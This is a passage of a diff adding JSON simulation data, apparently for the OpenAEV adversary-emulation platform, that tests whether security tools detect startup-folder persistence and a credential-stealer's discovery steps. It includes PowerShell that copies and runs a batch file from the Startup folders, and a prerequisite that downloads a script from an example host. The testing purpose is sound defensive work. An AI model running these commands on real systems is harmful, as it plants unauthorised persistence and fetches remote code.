<code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Shell Folders</code>\n* <code>HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Shell Folders</code>\n* <code>HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\User Shell Folders</code>\n\nThe following Registry keys can control automatic startup of services during boot:\n\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RunServicesOnce</code>\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\RunServicesOnce</code>\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RunServices</code>\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\RunServices</code>\n\nUsing policy settings to specify startup programs creates corresponding values in either of two Registry keys:\n\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run</code>\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run</code>\n\nPrograms listed in the load value of the registry key <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows</code> run automatically for the currently logged-on user.\n\nBy default, the multistring <code>BootExecute</code> value of the registry key <code>HKEY_LOCAL_MACHINE\\System\\CurrentControlSet\\Control\\Session Manager</code> is set to <code>autocheck autochk *</code>. This value causes Windows, at startup, to check the file-system integrity of the hard disks if the system has been shut down abnormally. Adversaries can add other programs or processes to this registry value which will automatically launch at boot.\n\nAdversaries can use these configuration locations to execute malware, such as remote access tools, to maintain persistence through system reboots. Adversaries may also use [Masquerading](https://attack.mitre.org/techniques/T1036) to make the Registry entries look as if they are associated with legitimate programs.",
+            "attack_pattern_external_id": "T1547.001",
+            "attack_pattern_id": "608be03b-49d3-524e-9594-362a92cc8542",
+            "attack_pattern_kill_chain_phases": [
+              {
+                "phase_description": "The adversary is trying to gain higher-level permissions.\n\nPrivilege Escalation consists of techniques that adversaries use to gain higher-level permissions on a system or network. Adversaries can often enter and explore a network with unprivileged access but require elevated permissions to follow through on their objectives. Common approaches are to take advantage of system weaknesses, misconfigurations, and vulnerabilities. Examples of elevated access include: \n\n* SYSTEM/root level\n* local administrator\n* user account with admin-like access \n* user accounts with access to specific system or perform specific function\n\nThese techniques often overlap with Persistence techniques, as OS features that let an adversary persist can execute in an elevated context.  ",
+                "phase_external_id": "TA0004",
+                "phase_id": "3e54007d-96fe-5757-b7e2-ae627e1a70b3",
+                "phase_kill_chain_name": "mitre-attack",
+                "phase_name": "Privilege Escalation",
+                "phase_order": 5,
+                "phase_shortname": "privilege-escalation",
+                "phase_stix_id": "x-mitre-tactic--5e29b093-294e-49e9-a803-dab3d73b77dd"
+              },
+              {
+                "phase_description": "The adversary is trying to maintain their foothold.\n\nPersistence consists of techniques that adversaries use to keep access to systems across restarts, changed credentials, and other interruptions that could cut off their access. Techniques used for persistence include any access, action, or configuration changes that let them maintain their foothold on systems, such as replacing or hijacking legitimate code or adding startup code. ",
+                "phase_external_id": "TA0003",
+                "phase_id": "eb59b995-a59d-5455-93ef-0c1903660a04",
+                "phase_kill_chain_name": "mitre-attack",
+                "phase_name": "Persistence",
+                "phase_order": 4,
+                "phase_shortname": "persistence",
+                "phase_stix_id": "x-mitre-tactic--5bc1d813-693e-4823-9961-abf9af4b0e92"
+              }
+            ],
+            "attack_pattern_name": "Registry Run Keys / Startup Folder"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"bbf0921b-e9bc-5b52-8484-0d5b960281be\",\"domains\":[{\"domain_color\":\"#389CFF\",\"domain_id\":\"ab6ca52b-c631-536f-85e2-dce8d960f3c4\",\"domain_name\":\"Endpoint\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"SIEM\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":\"text\",\"defaultValue\":\"./ExternalPayloads/T1547.001/src/batstartup.bat\",\"key\":\"batstartup_bat_atomicredteam_path\",\"label\":\"batstartup_bat_atomicredteam_path\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":true,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"text\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"Suspicious bat file run from startup Folder\",\"fr\":\"Suspicious bat file run from startup Folder\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Windows\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "ab6ca52b-c631-536f-85e2-dce8d960f3c4"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "bbf0921b-e9bc-5b52-8484-0d5b960281be",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "Suspicious bat file run from startup Folder",
+          "fr": "Suspicious bat file run from startup Folder"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
+          "command_content": "Copy-Item \"#{batstartup_bat_atomicredteam_path}\" \"$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\batstartup.bat\"\nCopy-Item \"#{batstartup_bat_atomicredteam_path}\" \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\batstartup.bat\"\nStart-Process \"$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\batstartup.bat\"\nStart-Process \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\batstartup.bat\"\n",
+          "command_executor": "psh",
+          "payload_arguments": [
+            {
+              "default_value": "./ExternalPayloads/T1547.001/src/batstartup.bat",
+              "description": null,
+              "key": "batstartup_bat_atomicredteam_path",
+              "separator": null,
+              "type": "text"
+            }
+          ],
+          "payload_cleanup_command": "Remove-Item \"$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\batstartup.bat\" -ErrorAction Ignore\nRemove-Item \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\batstartup.bat\" -ErrorAction Ignore\n",
+          "payload_cleanup_executor": "psh",
+          "payload_description": "bat files can be placed in and executed from the startup folder to maintain persistance\n\nUpon execution, cmd will be run and immediately closed. Additionally, the new files can be viewed in the \"$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"\nfolder and will also run when the computer is restarted and the user logs in.\n",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": true,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "PREVENTION"
+          ],
+          "payload_expected_security_platforms": {
+            "DETECTION": [
+              "EDR",
+              "XDR",
+              "SIEM"
+            ],
+            "PREVENTION": [
+              "EDR",
+              "XDR"
+            ]
+          },
+          "payload_external_id": "313d63ca-40af-5d06-a8ed-f06c80af50ac",
+          "payload_id": "74b19400-e41f-5a56-a7b8-962efcb74fa7",
+          "payload_name": "Suspicious bat file run from startup Folder",
+          "payload_output_parsers": [],
+          "payload_platforms": [
+            "Windows"
+          ],
+          "payload_prerequisites": [
+            {
+              "check_command": "if (Test-Path '#{batstartup_bat_atomicredteam_path}') {exit 0} else {exit 1}",
+              "description": null,
+              "executor": "psh",
+              "get_command": "New-Item -Type Directory (split-path \"#{batstartup_bat_atomicredteam_path}\") -ErrorAction ignore | Out-Null\nInvoke-WebRequest \"https://host.example.com/atomic-red-team/T1547.001/src/batstartup.bat\" -OutFile \"#{batstartup_bat_atomicredteam_path}\""
+            }
+          ],
+          "payload_source": "COMMUNITY",
+          "payload_status": "UNVERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "UNVERIFIED",
+        "injector_contract_platforms": [
+          "Windows"
+        ],
+        "injector_contract_providing": [],
+        "injector_contract_tags": [
+          "4fe166a6-78b2-5c38-b9ad-abfa0d68e45d",
+          "572169a3-f949-51b4-a568-7a097a141d59",
+          "ca959996-4b01-5278-a1f2-e3cb0e0395a8",
+          "cb20b19d-0058-5d29-8628-ef09152d27aa"
+        ],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "1. Establish all-users Startup persistence (T1547.001)"
+    },
+    {
+      "inject_all_teams": false,
+      "inject_city": null,
+      "inject_content": {
+        "expectations": [
+          {
+            "expectation_name": "Credential Manager enumeration and host discovery is detected",
+            "expectation_score": 100,
+            "expectation_type": "DETECTION"
+          },
+          {
+            "expectation_name": "Credential Manager enumeration and host discovery is prevented",
+            "expectation_score": 100,
+            "expectation_type": "PREVENTION"
+          }
+        ],
+        "obfuscator": "plain-text"
+      },
+      "inject_country": null,
+      "inject_depends_duration": 120,
+      "inject_depends_on": [],
+      "inject_description": "Emulates the stealer enumerating Windows Credential Manager entry names and gathering host and network information. Inert: it reads no secret, only entry names and system/network summaries, and writes one benign manifest under C:\\ProgramData. Cleanup removes the folder.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "75cd01ac-b443-5178-9d9d-3d4b0bdb2736",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "e1bc348e-e064-558b-86bd-db925cf402eb",
+          "domains": [
+            {
+              "domain_color": "#389CFF",
+              "domain_id": "ab6ca52b-c631-536f-85e2-dce8d960f3c4",
+              "domain_name": "Endpoint"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "SIEM",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "SerDia Stealer - Credential Manager and Host Discovery",
+            "fr": "SerDia Stealer - Credential Manager and Host Discovery"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Windows"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": "An adversary may attempt to get detailed information about the operating system and hardware, including version, patches, hotfixes, service packs, and architecture. Adversaries may use this information to shape follow-on behaviors, including whether or not the adversary fully infects the target and/or attempts specific actions. This behavior is distinct from [Local Storage Discovery](https://attack.mitre.org/techniques/T1680) which is an adversary's discovery of local drive, disks and/or volumes.\n\nTools such as [Systeminfo](https://attack.mitre.org/software/S0096) can be used to gather detailed system information. If running with privileged access, a breakdown of system data can be gathered through the <code>systemsetup</code> configuration tool on macOS. Adversaries may leverage a [Network Device CLI](https://attack.mitre.org/techniques/T1059/008) on network devices to gather detailed system information (e.g. <code>show version</code>).(Citation: US-CERT-TA18-106A) On ESXi servers, threat actors may gather system information from various esxcli utilities, such as `system hostname get` and `system version get`.(Citation: Crowdstrike Hypervisor Jackpotting Pt 2 2021)(Citation: Varonis)\n\nInfrastructure as a Service (IaaS) cloud providers such as AWS, GCP, and Azure allow access to instance and virtual machine information via APIs. Successful authenticated API calls can return data such as the operating system platform and status of a particular instance or the model view of a virtual machine.(Citation: Amazon Describe Instance)(Citation: Google Instances Resource)(Citation: Microsoft Virutal Machine API)\n\n[System Information Discovery](https://attack.mitre.org/techniques/T1082) combined with information gathered from other forms of discovery and reconnaissance can drive payload development and concealment.(Citation: OSX.FairyTale)(Citation: 20 macOS Common Tools and Techniques) ",
+            "attack_pattern_external_id": "T1082",
+            "attack_pattern_id": "af41e374-7cc0-5958-9f68-3916f6383ea7",
+            "attack_pattern_kill_chain_phases": [],
+            "attack_pattern_name": "System Information Discovery"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"e1bc348e-e064-558b-86bd-db925cf402eb\",\"domains\":[{\"domain_color\":\"#389CFF\",\"domain_id\":\"ab6ca52b-c631-536f-85e2-dce8d960f3c4\",\"domain_name\":\"Endpoint\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"SIEM\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"SerDia Stealer - Credential Manager and Host Discovery\",\"fr\":\"SerDia Stealer - Credential Manager and Host Discovery\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Windows\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "ab6ca52b-c631-536f-85e2-dce8d960f3c4"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "e1bc348e-e064-558b-86bd-db925cf402eb",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "SerDia Stealer - Credential Manager and Host Discovery",
+          "fr": "SerDia Stealer - Credential Manager and Host Discovery"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
